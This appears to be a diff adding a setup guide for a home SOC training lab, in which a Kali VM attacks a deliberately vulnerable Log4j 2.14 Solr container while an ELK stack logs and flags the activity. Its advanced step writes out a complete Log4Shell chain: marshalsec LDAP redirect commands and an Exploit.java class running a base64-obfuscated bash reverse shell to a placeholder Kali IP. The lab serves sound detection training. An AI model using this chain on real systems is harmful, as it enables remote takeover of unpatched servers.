@@ -1,0 +1,283 @@
+# SOC Investigation Lab — Complete Setup Guide
+# Windows Host + Kali VirtualBox + ELK Stack + Vulnerable Target
+
+======================================================================
+  ARCHITECTURE (what's actually running where)
+======================================================================
+
+  ┌─────────────────────────────────────────────────────┐
+  │  WINDOWS HOST                                       │
+  │                                                     │
+  │  ┌──────────────────┐   ┌─────────────────────┐    │
+  │  │  Docker          │   │  Docker             │    │
+  │  │  CORP-WEB-01     │   │  ELK Stack          │    │
+  │  │  (Solr + Log4j   │   │  Elasticsearch      │    │
+  │  │   2.14 — vuln)   │   │  Logstash           │    │
+  │  │  :8983           │   │  Kibana  :5601      │    │
+  │  └──────────────────┘   └─────────────────────┘    │
+  │         ↑ logs shipped via Filebeat                 │
+  └─────────────────────────────────────────────────────┘
+           ↑ attacks over VirtualBox Host-Only Network
+  ┌─────────────────────────────────────────────────────┐
+  │  KALI LINUX (VirtualBox VM)                         │
+  │  nmap / netcat / curl / log4shell exploit           │
+  └─────────────────────────────────────────────────────┘
+
+======================================================================
+  STEP 1 — WINDOWS: Install Prerequisites
+======================================================================
+
+1.1  Install Docker Desktop for Windows
+     → https://www.docker.com/products/docker-desktop/
+     → Enable WSL2 backend when prompted
+     → After install, open Docker Desktop and wait until it says "Running"
+
+1.2  Verify Docker works:
+     Open PowerShell and run:
+       docker --version
+       docker compose version
+
+======================================================================
+  STEP 2 — VIRTUALBOX: Set up Kali networking
+======================================================================
+
+This lets Kali talk to Docker containers on Windows.
+
+2.1  In VirtualBox → Settings → Network on your Kali VM:
+     Adapter 1: NAT          (for Kali internet access)
+     Adapter 2: Host-Only    (for talking to Windows/Docker)
+       → Click the dropdown → VirtualBox Host-Only Ethernet Adapter
+
+2.2  Start your Kali VM
+
+2.3  Inside Kali, find your IP on the host-only interface:
+       ip addr show eth1
+     Note this IP — it's your ATTACKER IP (e.g. 192.168.56.101)
+
+2.4  On Windows, find your host-only adapter IP:
+     Open PowerShell:
+       ipconfig
+     Look for "VirtualBox Host-Only Network" — note that IP
+     (usually 192.168.56.1)
+     This is how Kali reaches your Docker containers.
+
+======================================================================
+  STEP 3 — WINDOWS: Start the Vulnerable Target
+======================================================================
+
+3.1  Open PowerShell, navigate to the target folder:
+       cd C:\soc-lab\target
+     (copy the target folder from the downloaded lab files here)
+
+3.2  Start the vulnerable app:
+       docker compose up -d
+
+3.3  Verify it's running:
+       docker ps
+     You should see: CORP-WEB-01
+
+3.4  Test it in your browser:
+       http://localhost:8983
+     You should see Apache Solr admin panel — this is the "vulnerable app"
+
+3.5  Get the container's IP (Kali will attack this):
+       docker inspect CORP-WEB-01 | findstr "IPAddress"
+     Note this IP — put it in attack.sh as TARGET
+
+======================================================================
+  STEP 4 — WINDOWS: Start the ELK SIEM
+======================================================================
+
+4.1  In PowerShell, navigate to elk folder:
+       cd C:\soc-lab\elk
+
+4.2  Start ELK stack (first start takes 3-5 min to download images):
+       docker compose up -d
+
+4.3  Wait ~2 minutes, then open Kibana in your browser:
+       http://localhost:5601
+
+4.4  In Kibana:
+     → Go to Management → Stack Management → Index Patterns
+     → Create index pattern: soc-lab-logs-*
+     → Time field: @timestamp
+     → Click Create
+
+4.5  Go to Discover — you'll see logs flowing in as soon as the attack starts
+
+4.6  For a dashboard, go to:
+     Analytics → Dashboard → Create Dashboard
+     Add a "Lens" visualization for alert_severity field
+
+======================================================================
+  STEP 5 — KALI: Prepare attack tools
+======================================================================
+
+5.1  Open terminal in Kali
+
+5.2  Install tools if missing:
+       sudo apt update
+       sudo apt install -y nmap netcat-openbsd curl netdiscover
+
+5.3  Copy attack.sh to Kali (easiest way: shared folder or just paste it)
+     Then make it executable:
+       chmod +x attack.sh
+
+5.4  Edit attack.sh — set TARGET to your Docker container IP from Step 3.5:
+       nano attack.sh
+     Change line: TARGET="192.168.100.10"  → your actual container IP
+
+======================================================================
+  STEP 6 — RUN THE SIMULATION (the actual demo flow)
+======================================================================
+
+─── TERMINAL LAYOUT FOR THE DEMO ────────────────────────────────────
+Open 3 terminals in Kali:
+  Terminal 1: Run attack.sh (attacker)
+  Terminal 2: nc listener (receives reverse shell)
+  Terminal 3: Watch logs (optional)
+Open browser on Windows: http://localhost:5601 (Kibana / SIEM)
+
+─── PHASE 1: RECON ──────────────────────────────────────────────────
+
+  Kali Terminal 1:
+    ./attack.sh
+    → Choose option 1
+
+  What actually happens:
+    - netdiscover sends ARP requests → finds live hosts
+    - nmap sends TCP SYN packets → gets back open ports + service banners
+    - curl reads HTTP response headers → confirms Log4j version
+
+  Kibana: Go to Discover → filter by tag: recon
+    → You'll see the nmap scan logged as a MEDIUM alert
+
+─── PHASE 2: EXPLOITATION ───────────────────────────────────────────
+
+  Kali Terminal 2 (listener FIRST):
+    ./attack.sh
+    → Choose option 4
+    (leave this running, waiting for connection)
+
+  Kali Terminal 1:
+    ./attack.sh
+    → Choose option 2
+
+  What actually happens:
+    - curl sends HTTP request with JNDI payload in User-Agent header
+    - Log4j 2.14 LOGS the User-Agent (that's its job)
+    - While logging, it sees ${jndi:ldap://...} and actually RESOLVES it
+    - It tries to connect to your "LDAP server" (the IP in the payload)
+    - For the full shell: use marshalsec tool (see Advanced below)
+
+  Kibana: filter by tag: log4shell
+    → CRITICAL alert appears in real time
+
+─── PHASE 3: POST-EXPLOITATION ──────────────────────────────────────
+
+  Inside the reverse shell (Terminal 2):
+    Copy-paste commands from attack.sh option 3
+
+  Kibana: filter by tags: privesc, persistence
+    → New HIGH alerts appear as you run each command
+
+─── SOC DASHBOARD ───────────────────────────────────────────────────
+
+  Open soc-sim.html in browser (the file from earlier)
+  Everything in Phase 4-6 of the dashboard maps to what you just did
+
+======================================================================
+  STEP 7 — ADVANCED: Real reverse shell via marshalsec
+======================================================================
+
+For a real shell (not just demonstrating the HTTP request):
+
+7.1  In Kali, install Java and marshalsec:
+       sudo apt install -y default-jdk
+       git clone https://github.com/mbechler/marshalsec
+       cd marshalsec && mvn clean package -DskipTests
+
+7.2  Create the exploit payload class:
+       mkdir /tmp/exploit && cd /tmp/exploit
+       cat > Exploit.java << 'EOF'
+public class Exploit {
+  static {
+    try {
+      Runtime.getRuntime().exec(
+        "bash -c {echo,YmFzaCAtaSA+JiAvZGV2L3RjcC9LQUxJX0lQL0M0NDQ0IDA+JjE=}|{base64,-d}|{bash,-i}"
+      );
+    } catch (Exception e) {}
+  }
+}
+EOF
+       # Replace KALI_IP with your actual Kali IP before running:
+       # base64 encode: bash -i >& /dev/tcp/KALI_IP/4444 0>&1
+       javac Exploit.java
+       python3 -m http.server 8888   ← serves the exploit class
+
+7.3  Start marshalsec LDAP redirect:
+       java -cp target/marshalsec-0.0.3-SNAPSHOT-all.jar \
+         marshalsec.jndi.LDAPRefServer \
+         "http://KALI_IP:8888/#Exploit"
+
+7.4  Now send the payload (same as Phase 2, option 2)
+     The chain: Log4j → LDAP → HTTP → loads Exploit.class → bash reverse shell
+
+======================================================================
+  WHAT TO TELL INTERVIEWERS
+======================================================================
+
+"The lab runs three components:
+
+1. A deliberately vulnerable Apache Solr instance in Docker, running
+   Log4j 2.14.0 — the version affected by CVE-2021-44228.
+
+2. An ELK stack (Elasticsearch, Logstash, Kibana) acting as the SIEM.
+   Filebeat ships container logs to Logstash, which applies detection
+   rules — regex patterns for JNDI strings, unusual ports, UID changes,
+   cron modifications — and tags them with MITRE ATT&CK technique IDs
+   before indexing into Elasticsearch. Kibana visualizes the alerts.
+
+3. A Kali Linux VM running the attack: nmap for recon, a crafted HTTP
+   request to trigger the Log4Shell JNDI lookup, netcat to catch the
+   reverse shell, and manual post-exploitation commands.
+
+The full attack lifecycle — scan, exploit, shell, privilege escalation,
+persistence, exfiltration — generates real log data that flows into
+the SIEM in real time, exactly how it works in production SOC environments."
+
+======================================================================
+  TROUBLESHOOTING
+======================================================================
+
+Q: Docker containers won't start
+A: Make sure Docker Desktop is running (check system tray)
+   Run: docker compose down && docker compose up -d
+
+Q: Kali can't reach the target
+A: Check VirtualBox Host-Only adapter is set on Kali VM
+   On Windows: ipconfig → note VirtualBox Host-Only IP
+   On Kali: ping that IP — if it works, use it as your gateway
+
+Q: Kibana shows no logs
+A: Wait 2-3 min after starting ELK
+   Check Logstash is running: docker logs logstash
+   Check Filebeat: docker logs filebeat
+
+Q: No reverse shell connection
+A: The full shell requires marshalsec + exploit class (Step 7)
+   The payload in Phase 2 alone only triggers the LDAP lookup
+
+======================================================================
+  LAB FOLDER STRUCTURE
+======================================================================
+
+soc-lab/
+├── target/
+│   ├── docker-compose.yml   ← vulnerable Solr + Filebeat
+│   └── filebeat.yml         ← ships logs to Logstash
+├── elk/
+│   ├── docker-compose.yml   ← Elasticsearch + Kibana + Logstash
+│   └── logstash.conf        ← detection rules + parsing
+└── kali/
+    └── attack.sh            ← all attack commands (run in Kali VM)
